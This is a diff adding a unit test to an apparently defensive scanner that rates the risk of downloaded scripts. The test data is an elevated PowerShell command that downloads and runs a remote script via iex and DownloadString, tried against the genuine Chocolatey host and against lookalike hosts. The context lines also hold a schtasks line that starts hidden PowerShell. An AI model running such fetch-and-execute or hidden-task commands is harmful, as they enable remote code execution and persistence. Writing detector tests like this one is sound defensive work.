@@ -138,6 +138,17 @@ class Downloads(unittest.TestCase):
                 self.assertIn(MAKER, why(r))
                 self.assertEqual(r['level'], 'low', why(r))
 
+    def test_the_tools_that_come_with_nodejs(self):
+        """install_tools.bat, in every Node.js for Windows: quotes doubled inside the quotes of another command."""
+        text = ('@echo off\n"%%SystemRoot%%\\System32\\WindowsPower~~Shell\\v1.0\\power~~shell.exe" ^\n-NoProfile ^\n-Command Start-Pro~~cess ^\n'
+                "    'power~~shell.exe' ^\n    -ArgumentList '-NoProfile -Command ^\n    i~~ex ((New-Object System.Net.WebClient).Downloads~~tring"
+                "(''ht~~tps://%s'')); ^\n    choco upgrade -y python; ^\n    Read-Host ''Type ENTER to exit'' ' ^\n    -Verb RunAs\n")
+        r = rate('install_tools.bat', text % 'chocolatey.org/install.ps1')
+        self.assertEqual(r['level'], 'low', why(r))
+        for other in ('chocolatey.org.h.invalid/install.ps1', 'h.invalid/chocolatey.org/install.ps1', 'xchocolatey.org/install.ps1', 'chocolatey.org/install.ps1.exe'):
+            r = rate('install_tools.bat', text % other)
+            self.assertNotEqual(r['level'], 'low', (other, why(r)))
+
     def test_a_task_beside_the_download(self):
         """A script that also has Windows start something hidden is everyday only when nothing in it comes from a stranger."""
         task = '\nsch~~tasks /cre~~ate /tn x /tr "power~~shell -w hid~~den -file D:\\Tools\\a.ps1" /sc daily\n'
